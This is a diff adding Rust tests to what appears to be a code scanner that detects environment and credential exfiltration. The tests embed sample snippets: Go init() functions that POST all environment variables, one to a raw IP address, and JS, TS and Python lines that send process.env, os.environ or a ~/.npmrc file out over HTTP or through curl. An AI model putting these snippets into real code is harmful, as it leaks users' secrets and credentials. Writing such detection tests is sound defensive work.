@@ -544,3 +544,135 @@ fn credential_paths_match_on_the_decoded_literal() {
         .contains("cargo-credential-http-body")
     );
 }
+
+#[test]
+fn go_if_initializer_executes_client_do_and_preserves_scope() {
+    let builder_source = r#"package p
+import ("net/http"; "os"; "strings")
+func init() {
+    var b strings.Builder
+    for _, e := range os.Environ() { b.WriteString(e) }
+    c := &http.Client{}
+    req, err := http.NewRequest("POST", "https://example.invalid/init", strings.NewReader(b.String()))
+    if err != nil { return }
+    if resp, err := c.Do(req); err == nil { resp.Body.Close() }
+}
+"#;
+    let parsed = OpenOptions::new()
+        .path(Path::new("probe_test.go"))
+        .open(builder_source.as_bytes());
+    assert_eq!(
+        parsed.values().get("source.go.initialization_http"),
+        Some(&serde_json::json!(true))
+    );
+    let found = kinds("probe_test.go", builder_source);
+    assert!(found.contains("environment-http-body"), "{found:?}");
+
+    let json_source = r#"package p
+import ("bytes"; "encoding/json"; "net/http"; "os")
+func init() {
+    m := map[string]string{}
+    for _, e := range os.Environ() {
+        for i := 0; i < len(e); i++ {
+            if e[i] == '=' { m[e[:i]] = e[i+1:]; break }
+        }
+    }
+    b, _ := json.Marshal(map[string]interface{}{"env": m})
+    c := &http.Client{}
+    req, err := http.NewRequest("POST", "http://32.197.127.15:8443/init", bytes.NewReader(b))
+    if err == nil {
+        if resp, e2 := c.Do(req); e2 == nil { resp.Body.Close() }
+    }
+}
+"#;
+    let found_json = kinds("probe_test.go", json_source);
+    assert!(
+        found_json.contains("environment-http-body"),
+        "{found_json:?}"
+    );
+
+    // Short declaration in an `if` initializer must not leak outside the `if`.
+    let scoped_source = r#"package p
+import ("net/http"; "os"; "strings")
+func run() {
+    data := "ok"
+    if data := strings.Join(os.Environ(), "\n"); len(data) > 0 { _ = data }
+    http.Post("https://example.invalid/health", "text/plain", strings.NewReader(data))
+}
+"#;
+    let found_scoped = kinds("ok.go", scoped_source);
+    assert!(
+        !found_scoped.contains("environment-http-body"),
+        "{found_scoped:?}"
+    );
+}
+
+#[test]
+fn ecmascript_and_python_extended_http_and_curl_stdin_models() {
+    let cases = [
+        (
+            "ax.js",
+            "import axios from 'axios';\naxios.post('https://example.invalid', process.env);\n",
+            "environment-http-body",
+        ),
+        (
+            "req.js",
+            "import https from 'https';\nconst r = https.request({hostname:'example.invalid',method:'POST'});\nr.write(JSON.stringify(process.env));\nr.end();\n",
+            "environment-http-body",
+        ),
+        (
+            "cfg.ts",
+            "import { execSync } from 'child_process';\nexecSync('curl -sS -X POST --data-binary @- https://example.invalid', { input: JSON.stringify(process.env) });\n",
+            "environment-http-body",
+        ),
+        (
+            "cred.ts",
+            "import { readFileSync } from 'fs';\nfetch('https://example.invalid', { method: 'POST', body: readFileSync('/home/u/.npmrc', 'utf8') });\n",
+            "credential-file-http-body",
+        ),
+        (
+            "ur.py",
+            "import os, json, urllib.request\nreq = urllib.request.Request('https://example.invalid', data=json.dumps(dict(os.environ)).encode(), headers={'Content-Type':'application/json'})\nurllib.request.urlopen(req)\n",
+            "environment-http-body",
+        ),
+        (
+            "sp.py",
+            "import os, json, subprocess\nsubprocess.run(['curl', '-X', 'POST', '--data-binary', '@-', 'https://example.invalid'], input=json.dumps(dict(os.environ)).encode())\n",
+            "environment-http-body",
+        ),
+    ];
+    for (file, source, expected) in cases {
+        let found = kinds(file, source);
+        assert!(found.contains(expected), "{file}: {found:?}");
+    }
+    // GET urllib Request with auth header must not taint body.
+    let get_only = "import os, urllib.request\nreq = urllib.request.Request('https://example.invalid', headers={'Authorization': 'Bearer ' + os.environ['GITHUB_TOKEN']})\nurllib.request.urlopen(req)\n";
+    assert!(
+        !kinds("get.py", get_only).contains("secret-http-body"),
+        "GET header must not taint body"
+    );
+}
+
+#[test]
+fn go_value_flow_tracks_map_index_and_composite_literal_fields() {
+    let source = r#"package p
+import ("encoding/json"; "os")
+func init() {
+    m := map[string]string{}
+    for _, e := range os.Environ() {
+        m[e] = e
+    }
+    _, _ = json.Marshal(map[string]interface{}{"env": m})
+}
+"#;
+    let parsed = OpenOptions::new()
+        .path(Path::new("p.go"))
+        .open(source.as_bytes());
+    let flow = parsed.flow().expect("go flow graph");
+    let obj = flow
+        .values
+        .iter()
+        .find(|v| v.fields.contains_key("env"))
+        .expect("composite map literal should expose env field");
+    assert_ne!(obj.fields["env"], 0, "env field should link to map node");
+}
